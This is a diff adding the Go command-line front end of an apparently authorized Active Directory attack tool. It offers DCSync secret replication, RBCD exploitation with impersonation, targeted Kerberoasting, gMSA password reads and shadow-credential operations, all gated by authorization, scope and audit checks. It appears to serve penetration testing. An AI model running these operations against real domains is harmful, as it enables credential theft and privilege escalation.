@@ -1,0 +1,536 @@
+// Package adops implements the adioe-adops CLI: authorized AD operations
+// (DCSync, RBCD read/write/clear, gMSA password read). Every capability runs
+// through the shared operate policy gate and audit envelope.
+package adops
+
+import (
+	"flag"
+	"fmt"
+	"io"
+	"strings"
+
+	"github.com/Ganron007/AD-IOE/internal/adapters/directory"
+	"github.com/Ganron007/AD-IOE/internal/adapters/kerberos"
+	"github.com/Ganron007/AD-IOE/internal/adapters/rpc"
+	"github.com/Ganron007/AD-IOE/internal/cli"
+	"github.com/Ganron007/AD-IOE/internal/core/model"
+	"github.com/Ganron007/AD-IOE/internal/core/policy"
+	corews "github.com/Ganron007/AD-IOE/internal/core/workspace"
+	"github.com/Ganron007/AD-IOE/internal/packs/operate/internal/oprun"
+)
+
+// Run executes the adioe-adops CLI.
+func Run(args []string, stdout, stderr io.Writer) int {
+	if len(args) == 0 {
+		usage(stderr)
+		return cli.ExitUsage
+	}
+	switch args[0] {
+	case "dcsync":
+		return runDCSync(args[1:], stdout, stderr)
+	case "rbcd":
+		return runRBCD(args[1:], stdout, stderr)
+	case "gmsa":
+		return runGMSA(args[1:], stdout, stderr)
+	case "targeted-kerberoast":
+		return runTargetedKerberoast(args[1:], stdout, stderr)
+	case "shadowcred":
+		if len(args) > 1 && (strings.EqualFold(args[1], "add") || strings.EqualFold(args[1], "auth")) {
+			return runShadowCredAuth(args[1:], stdout, stderr)
+		}
+		return runShadowCred(args[1:], stdout, stderr)
+	case "acl":
+		return runACLOps(args[1:], stdout, stderr)
+	case "backupkey":
+		return runBackupKey(args[1:], stdout, stderr)
+	case "account":
+		return runAccountOps(args[1:], stdout, stderr)
+	case "export-secrets":
+		return runExportSecrets(args[1:], stdout, stderr)
+	case "version", "--version", "-v":
+		fmt.Fprintf(stdout, "adioe-adops %s\n", cli.Version)
+		return cli.ExitOK
+	case "help", "-h", "--help":
+		usage(stdout)
+		return cli.ExitOK
+	default:
+		fmt.Fprintf(stderr, "unknown command %q\n\n", args[0])
+		usage(stderr)
+		return cli.ExitUsage
+	}
+}
+
+func usage(w io.Writer) {
+	fmt.Fprint(w, `adioe-adops — authorized Active Directory operations (operate; engagement workspace required)
+
+Usage:
+  adioe-adops dcsync [flags] (--all --nc <NC DN> | --dn <DN> | --account DOMAIN\user | --upn <UPN>)
+  adioe-adops rbcd read|write|clear|exploit [flags] --target <DN> [--sid <SID>]...
+  adioe-adops gmsa [flags] --target <gMSA DN>
+  adioe-adops targeted-kerberoast [flags] --target <DN> --spn <SPN>
+  adioe-adops shadowcred add|auth|list|remove [flags] --target <DN>
+  adioe-adops acl grant|remove|exploit [flags] --target <DN> --sid <SID> [--right <right>]...
+  adioe-adops backupkey [flags] [--out <file>]
+  adioe-adops account local-admins|alias-members [flags] [--host <host>] [--rid <n>]
+  adioe-adops export-secrets [flags] --input <secretsdump-file> [--out <file>]
+  adioe-adops version
+
+Common flags:
+  -w, --workspace <dir>   Engagement workspace (kind=engagement, profile=operate; required)
+  --authorized            Required explicit authorization flag for operate capabilities
+  --dry-run               Run the policy gate + audit record only; perform no network I/O
+  --dc <host>             Domain controller host (required; must be in scope)
+  -u, --user <name>       Username
+  -p, --password <pw>     Password
+  -d, --domain <domain>   Domain
+  -H, --hashes <LM:NT>    NTLM hashes
+  --port <n>              LDAP port for rbcd/gmsa (default 389, or 636 with --ldaps)
+  --json                  JSON output where supported
+
+Exit codes: 0 ok, 1 error, 2 usage, 3 policy denied, 4 verification failed.
+`)
+}
+
+func newFlagSet(name, usageLine string, stderr io.Writer) *flag.FlagSet {
+	fs := flag.NewFlagSet(name, flag.ContinueOnError)
+	fs.SetOutput(stderr)
+	fs.Usage = func() { fmt.Fprintln(stderr, usageLine) }
+	return fs
+}
+
+type common struct {
+	auth       cli.AuthFlags
+	wsDir      string
+	authorized bool
+	dryRun     bool
+	confirmed  bool
+	port       int
+	asJSON     bool
+}
+
+func registerCommon(fs *flag.FlagSet, c *common) {
+	c.auth.Register(fs)
+	fs.StringVar(&c.wsDir, "workspace", "", "engagement workspace directory")
+	fs.StringVar(&c.wsDir, "w", "", "engagement workspace directory (alias)")
+	fs.BoolVar(&c.authorized, "authorized", false, "explicit authorization for operate capability")
+	fs.BoolVar(&c.dryRun, "dry-run", false, "policy gate + audit only, no network I/O")
+	fs.BoolVar(&c.confirmed, "confirm", false, "confirm destructive action")
+	fs.IntVar(&c.port, "port", 0, "LDAP port for rbcd/gmsa")
+	fs.BoolVar(&c.asJSON, "json", false, "JSON output")
+}
+
+func capability(id, summary, risk string, mutation model.Mutation) policy.Capability {
+	return policy.Capability{
+		ID: id, Tool: "adioe-adops", Pillar: policy.PillarOperate, Summary: summary,
+		Mutation: mutation, TargetKinds: []string{"ldap", "drsuapi"},
+		RequiresEngagement: true, RequiresScope: true, Risk: risk,
+	}
+}
+
+func (c *common) connectLDAP() (*directory.Client, error) {
+	return c.connectLDAPDial("")
+}
+
+func (c *common) connectLDAPDial(dialHost string) (*directory.Client, error) {
+	return directory.Connect(directory.ConnectOptions{
+		Host: strings.TrimSpace(c.auth.DC), DialHost: dialHost, Port: c.port, Domain: c.auth.Domain, User: c.auth.User,
+		Password: c.auth.Password, Hashes: c.auth.Hashes, UseLDAPS: c.auth.LDAPS,
+		UseKerberos: c.auth.Kerberos, StartTLS: c.auth.StartTLS, InsecureSkipVerify: c.auth.Insecure,
+	})
+}
+
+func (c *common) connectLDAPPinned(approved []policy.Endpoint) (*directory.Client, error) {
+	dialHost := ""
+	if (!c.auth.LDAPS && !c.auth.StartTLS) || c.auth.Insecure {
+		if host := approvedHost(approved, ""); host != strings.TrimSpace(c.auth.DC) {
+			dialHost = host
+		}
+	}
+	return c.connectLDAPDial(dialHost)
+}
+
+func approvedHost(approved []policy.Endpoint, fallback string) string {
+	if len(approved) == 0 {
+		return fallback
+	}
+	return approved[0].DialHost()
+}
+
+func endpointFor(host string, port int, defaultPort int) policy.Endpoint {
+	if port == 0 {
+		port = defaultPort
+	}
+	return policy.Endpoint{Host: strings.TrimSpace(host), Port: port}
+}
+
+func (c *common) ldapEndpoint() policy.Endpoint {
+	port := c.port
+	if port == 0 {
+		if c.auth.LDAPS {
+			port = 636
+		} else {
+			port = 389
+		}
+	}
+	return policy.Endpoint{Host: strings.TrimSpace(c.auth.DC), Port: port}
+}
+
+func runDCSync(args []string, stdout, stderr io.Writer) int {
+	fs := newFlagSet("dcsync", "usage: adioe-adops dcsync [flags] (--all --nc <DN> | --dn <DN> | --account DOMAIN\\user | --upn <UPN>)", stderr)
+	var c common
+	registerCommon(fs, &c)
+	all := fs.Bool("all", false, "replicate the whole naming context")
+	nc := fs.String("nc", "", "naming context DN for --all")
+	dn := fs.String("dn", "", "target account DN")
+	account := fs.String("account", "", "target account DOMAIN\\user")
+	upn := fs.String("upn", "", "target account UPN")
+	if err := cli.ParseInterspersed(fs, args); err != nil {
+		return cli.ExitUsage
+	}
+	if fs.NArg() != 0 {
+		fmt.Fprintln(stderr, "error: unexpected positional arguments")
+		return cli.ExitUsage
+	}
+	if strings.TrimSpace(c.auth.DC) == "" {
+		fmt.Fprintln(stderr, "error: --dc <host> is required")
+		return cli.ExitUsage
+	}
+	selectors := 0
+	if *all {
+		selectors++
+	}
+	if *dn != "" {
+		selectors++
+	}
+	if *account != "" {
+		selectors++
+	}
+	if *upn != "" {
+		selectors++
+	}
+	if selectors != 1 || (*all && strings.TrimSpace(*nc) == "") {
+		fmt.Fprintln(stderr, "error: exactly one of --all --nc <DN>, --dn, --account or --upn is required")
+		return cli.ExitUsage
+	}
+	kdc := strings.TrimSpace(c.auth.DC)
+	opts := rpc.DCSyncOptions{Host: kdc, Domain: c.auth.Domain, User: c.auth.User, Password: c.auth.Password, Hashes: c.auth.Hashes}
+	asJSON := c.asJSON
+	printAccounts := func(accounts []rpc.DCSyncAccountSecrets) {
+		if asJSON {
+			_ = cli.WriteJSON(stdout, accounts)
+			return
+		}
+		for _, a := range accounts {
+			fmt.Fprintln(stdout, a.SecretsdumpLine())
+		}
+	}
+	return oprun.ExecutePinned(oprun.Spec{
+		Capability:   capability("operate.adops.dcsync", "Replicate AD secrets via DRSUAPI (DCSync)", "high", model.MutationWrite),
+		WorkspaceDir: c.wsDir, Authorized: c.authorized, DryRun: c.dryRun,
+		Targets: []string{kdc}, Endpoints: []policy.Endpoint{endpointFor(kdc, 0, 135)}, Args: args,
+	}, stdout, stderr, func(w *corews.Workspace, approved []policy.Endpoint) (string, []string, error) {
+		opts.Host = approvedHost(approved, kdc)
+		if *all {
+			accounts, err := rpc.DCSyncAll(opts, *nc)
+			if err != nil {
+				return "", nil, err
+			}
+			printAccounts(accounts)
+			return fmt.Sprintf("DCSync completed for %d account(s)", len(accounts)), nil, nil
+		}
+		var (
+			sec rpc.DCSyncAccountSecrets
+			err error
+		)
+		switch {
+		case *dn != "":
+			sec, err = rpc.DCSyncByDN(opts, *dn)
+		case *account != "":
+			sec, err = rpc.DCSyncByAccount(opts, *account)
+		default:
+			sec, err = rpc.DCSyncByUPN(opts, *upn)
+		}
+		if err != nil {
+			return "", nil, err
+		}
+		printAccounts([]rpc.DCSyncAccountSecrets{sec})
+		return fmt.Sprintf("DCSync completed for %s", sec.SAMAccountName), nil, nil
+	})
+}
+
+func runRBCD(args []string, stdout, stderr io.Writer) int {
+	if len(args) == 0 {
+		fmt.Fprintln(stderr, "usage: adioe-adops rbcd read|write|clear [flags] --target <DN> [--sid <SID>]...")
+		return cli.ExitUsage
+	}
+	action := strings.ToLower(args[0])
+	switch action {
+	case "read", "write", "clear", "exploit":
+	default:
+		fmt.Fprintf(stderr, "error: unknown rbcd action %q (valid: read, write, clear, exploit)\n", args[0])
+		return cli.ExitUsage
+	}
+	fs := newFlagSet("rbcd "+action, "usage: adioe-adops rbcd read|write|clear|exploit [flags] --target <DN> [--sid <SID>]...", stderr)
+	var c common
+	registerCommon(fs, &c)
+	target := fs.String("target", "", "target object DN")
+	var sids cli.StringList
+	fs.Var(&sids, "sid", "allowed SID (repeatable; write/exploit)")
+	impersonate := fs.String("impersonate", "", "user to impersonate (exploit)")
+	out := fs.String("out", "", "write service ticket to kirbi file (exploit)")
+	if err := cli.ParseInterspersed(fs, args[1:]); err != nil {
+		return cli.ExitUsage
+	}
+	if fs.NArg() != 0 {
+		fmt.Fprintln(stderr, "error: unexpected positional arguments")
+		return cli.ExitUsage
+	}
+	if strings.TrimSpace(c.auth.DC) == "" {
+		fmt.Fprintln(stderr, "error: --dc <host> is required")
+		return cli.ExitUsage
+	}
+	if strings.TrimSpace(*target) == "" {
+		fmt.Fprintln(stderr, "error: --target <DN> is required")
+		return cli.ExitUsage
+	}
+	if action == "write" && len(sids) == 0 {
+		fmt.Fprintln(stderr, "error: at least one --sid is required for rbcd write")
+		return cli.ExitUsage
+	}
+	if action == "exploit" && (len(sids) == 0 || strings.TrimSpace(c.auth.SPN) == "" || strings.TrimSpace(*impersonate) == "") {
+		fmt.Fprintln(stderr, "error: rbcd exploit requires --sid, --spn and --impersonate")
+		return cli.ExitUsage
+	}
+	mutation := model.MutationRead
+	risk := "medium"
+	if action != "read" {
+		mutation = model.MutationWrite
+		risk = "high"
+	}
+	kdc := strings.TrimSpace(c.auth.DC)
+	dn := *target
+	allowed := []string(sids)
+	asJSON := c.asJSON
+	return oprun.ExecutePinned(oprun.Spec{
+		Capability:   capability("operate.adops.rbcd."+action, "RBCD "+action+" operation", risk, mutation),
+		WorkspaceDir: c.wsDir, Authorized: c.authorized, DryRun: c.dryRun,
+		Targets: []string{kdc}, Endpoints: []policy.Endpoint{c.ldapEndpoint()}, Args: args,
+	}, stdout, stderr, func(w *corews.Workspace, approved []policy.Endpoint) (string, []string, error) {
+		client, err := c.connectLDAPPinned(approved)
+		if err != nil {
+			return "", nil, err
+		}
+		defer client.Close()
+		switch action {
+		case "read":
+			out, err := client.ReadRBCD(dn)
+			if err != nil {
+				return "", nil, err
+			}
+			if asJSON {
+				_ = cli.WriteJSON(stdout, out)
+			} else if len(out) == 0 {
+				fmt.Fprintln(stdout, "no RBCD entries")
+			} else {
+				for _, sid := range out {
+					fmt.Fprintln(stdout, sid)
+				}
+			}
+			return fmt.Sprintf("RBCD read completed for %s", dn), nil, nil
+		case "write":
+			if err := client.WriteRBCD(dn, allowed...); err != nil {
+				return "", nil, err
+			}
+			return fmt.Sprintf("RBCD updated for %s (%d allowed SID(s))", dn, len(allowed)), nil, nil
+		case "exploit":
+			c.auth.DC = approvedHost(approved, c.auth.DC)
+			return runRBCDExploit(client, c, dn, allowed, c.auth.SPN, *impersonate, *out, stdout)
+		default:
+			if err := client.ClearRBCD(dn); err != nil {
+				return "", nil, err
+			}
+			return fmt.Sprintf("RBCD cleared for %s", dn), nil, nil
+		}
+	})
+}
+
+func ntHashOnly(hashes string) string {
+	h := strings.TrimSpace(hashes)
+	if i := strings.LastIndex(h, ":"); i >= 0 {
+		return strings.TrimSpace(h[i+1:])
+	}
+	return h
+}
+
+func runTargetedKerberoast(args []string, stdout, stderr io.Writer) int {
+	fs := newFlagSet("targeted-kerberoast", "usage: adioe-adops targeted-kerberoast [flags] --target <DN> --spn <SPN>", stderr)
+	var c common
+	registerCommon(fs, &c)
+	target := fs.String("target", "", "target object DN")
+	format := fs.String("format", "hashcat", "hash format: hashcat or john")
+	if err := cli.ParseInterspersed(fs, args); err != nil {
+		return cli.ExitUsage
+	}
+	if fs.NArg() != 0 {
+		fmt.Fprintln(stderr, "error: unexpected positional arguments")
+		return cli.ExitUsage
+	}
+	if strings.TrimSpace(c.auth.DC) == "" || strings.TrimSpace(*target) == "" || strings.TrimSpace(c.auth.SPN) == "" {
+		fmt.Fprintln(stderr, "error: --dc, --target and --spn are required")
+		return cli.ExitUsage
+	}
+	kdc := strings.TrimSpace(c.auth.DC)
+	dn, spn, fmtName := *target, c.auth.SPN, *format
+	realm := strings.ToUpper(strings.TrimSpace(c.auth.Domain))
+	kopts := kerberos.ClientOptions{Username: c.auth.User, Realm: realm, KDC: kdc, Password: c.auth.Password, NTHashHex: ntHashOnly(c.auth.Hashes), AESKeyHex: c.auth.AESKey, KeytabPath: c.auth.Keytab, PreferRC4: true}
+	return oprun.ExecutePinned(oprun.Spec{
+		Capability:   capability("operate.adops.targeted-kerberoast", "Temporarily set an SPN and Kerberoast the target", "high", model.MutationWrite),
+		WorkspaceDir: c.wsDir, Authorized: c.authorized, DryRun: c.dryRun, Targets: []string{kdc},
+		Endpoints: []policy.Endpoint{c.ldapEndpoint(), endpointFor(kdc, 0, 88)}, Args: args,
+	}, stdout, stderr, func(w *corews.Workspace, approved []policy.Endpoint) (string, []string, error) {
+		kopts.KDC = approvedHost(approved, kdc)
+		client, err := c.connectLDAPPinned(approved)
+		if err != nil {
+			return "", nil, err
+		}
+		defer client.Close()
+		var hash string
+		if err := client.TargetedKerberoast(dn, spn, func() error {
+			var kerbErr error
+			hash, kerbErr = kerberos.Kerberoast(kopts, spn, fmtName)
+			return kerbErr
+		}); err != nil {
+			return "", nil, err
+		}
+		fmt.Fprintln(stdout, hash)
+		return fmt.Sprintf("targeted Kerberoast completed for %s (hash printed to stdout)", dn), nil, nil
+	})
+}
+
+func runShadowCred(args []string, stdout, stderr io.Writer) int {
+	if len(args) == 0 {
+		fmt.Fprintln(stderr, "usage: adioe-adops shadowcred list|remove [flags] --target <DN>")
+		return cli.ExitUsage
+	}
+	action := strings.ToLower(args[0])
+	if action != "list" && action != "remove" {
+		fmt.Fprintf(stderr, "error: unknown shadowcred action %q (valid: list, remove)\n", args[0])
+		return cli.ExitUsage
+	}
+	fs := newFlagSet("shadowcred "+action, "usage: adioe-adops shadowcred list|remove [flags] --target <DN> [--identifier <id>]", stderr)
+	var c common
+	registerCommon(fs, &c)
+	target := fs.String("target", "", "target object DN")
+	identifier := fs.String("identifier", "", "remove only this KeyCredentialLink identifier")
+	all := fs.Bool("all", false, "remove every KeyCredentialLink (requires --confirm)")
+	if err := cli.ParseInterspersed(fs, args[1:]); err != nil {
+		return cli.ExitUsage
+	}
+	if fs.NArg() != 0 {
+		fmt.Fprintln(stderr, "error: unexpected positional arguments")
+		return cli.ExitUsage
+	}
+	if strings.TrimSpace(c.auth.DC) == "" || strings.TrimSpace(*target) == "" {
+		fmt.Fprintln(stderr, "error: --dc and --target are required")
+		return cli.ExitUsage
+	}
+	if action == "remove" && strings.TrimSpace(*identifier) == "" && !*all {
+		fmt.Fprintln(stderr, "error: shadowcred remove requires --identifier <id> or explicit --all")
+		return cli.ExitUsage
+	}
+	kdc, dn := strings.TrimSpace(c.auth.DC), *target
+	if action == "list" {
+		return oprun.ExecutePinned(oprun.Spec{
+			Capability:   capability("operate.adops.shadowcred.list", "List KeyCredentialLink entries", "medium", model.MutationRead),
+			WorkspaceDir: c.wsDir, Authorized: c.authorized, DryRun: c.dryRun, Targets: []string{kdc},
+			Endpoints: []policy.Endpoint{c.ldapEndpoint()}, Args: args,
+		}, stdout, stderr, func(w *corews.Workspace, approved []policy.Endpoint) (string, []string, error) {
+			client, err := c.connectLDAPPinned(approved)
+			if err != nil {
+				return "", nil, err
+			}
+			defer client.Close()
+			vals, err := client.GetKeyCredentialLinks(dn)
+			if err != nil {
+				return "", nil, err
+			}
+			if c.asJSON {
+				_ = cli.WriteJSON(stdout, vals)
+			} else {
+				for _, v := range vals {
+					fmt.Fprintln(stdout, v)
+				}
+			}
+			return fmt.Sprintf("%d KeyCredentialLink entr(ies) for %s", len(vals), dn), nil, nil
+		})
+	}
+	return oprun.ExecutePinned(oprun.Spec{
+		Capability:   capability("operate.adops.shadowcred.remove", "Remove KeyCredentialLink entries", "high", model.MutationDestructive),
+		WorkspaceDir: c.wsDir, Authorized: c.authorized, DryRun: c.dryRun, Confirmed: c.confirmed, Targets: []string{kdc},
+		Endpoints: []policy.Endpoint{c.ldapEndpoint()}, Args: args,
+	}, stdout, stderr, func(w *corews.Workspace, approved []policy.Endpoint) (string, []string, error) {
+		client, err := c.connectLDAPPinned(approved)
+		if err != nil {
+			return "", nil, err
+		}
+		defer client.Close()
+		keep := keepKeyCredentialExcept(*identifier)
+		if *all {
+			keep = func([]byte) bool { return false }
+		}
+		if err := client.RemoveKeyCredentialLinks(dn, keep); err != nil {
+			return "", nil, err
+		}
+		return fmt.Sprintf("KeyCredentialLink entries removed for %s", dn), nil, nil
+	})
+}
+
+func runGMSA(args []string, stdout, stderr io.Writer) int {
+	fs := newFlagSet("gmsa", "usage: adioe-adops gmsa [flags] --target <gMSA DN>", stderr)
+	var c common
+	registerCommon(fs, &c)
+	target := fs.String("target", "", "gMSA object DN")
+	if err := cli.ParseInterspersed(fs, args); err != nil {
+		return cli.ExitUsage
+	}
+	if fs.NArg() != 0 {
+		fmt.Fprintln(stderr, "error: unexpected positional arguments")
+		return cli.ExitUsage
+	}
+	if strings.TrimSpace(c.auth.DC) == "" {
+		fmt.Fprintln(stderr, "error: --dc <host> is required")
+		return cli.ExitUsage
+	}
+	if strings.TrimSpace(*target) == "" {
+		fmt.Fprintln(stderr, "error: --target <gMSA DN> is required")
+		return cli.ExitUsage
+	}
+	kdc := strings.TrimSpace(c.auth.DC)
+	dn := *target
+	asJSON := c.asJSON
+	return oprun.ExecutePinned(oprun.Spec{
+		Capability:   capability("operate.adops.gmsa", "Read a gMSA managed password", "high", model.MutationWrite),
+		WorkspaceDir: c.wsDir, Authorized: c.authorized, DryRun: c.dryRun,
+		Targets: []string{kdc}, Endpoints: []policy.Endpoint{c.ldapEndpoint()}, Args: args,
+	}, stdout, stderr, func(w *corews.Workspace, approved []policy.Endpoint) (string, []string, error) {
+		client, err := c.connectLDAPPinned(approved)
+		if err != nil {
+			return "", nil, err
+		}
+		defer client.Close()
+		password, hash, err := client.ReadGMSAPassword(dn)
+		if err != nil {
+			return "", nil, err
+		}
+		if asJSON {
+			_ = cli.WriteJSON(stdout, struct {
+				DN       string `json:"dn"`
+				Password string `json:"password"`
+				NTHash   string `json:"nt_hash"`
+			}{DN: dn, Password: password, NTHash: hash})
+		} else {
+			fmt.Fprintf(stdout, "password: %s\nnt_hash: %s\n", password, hash)
+		}
+		return fmt.Sprintf("gMSA password read for %s", dn), nil, nil
+	})
+}
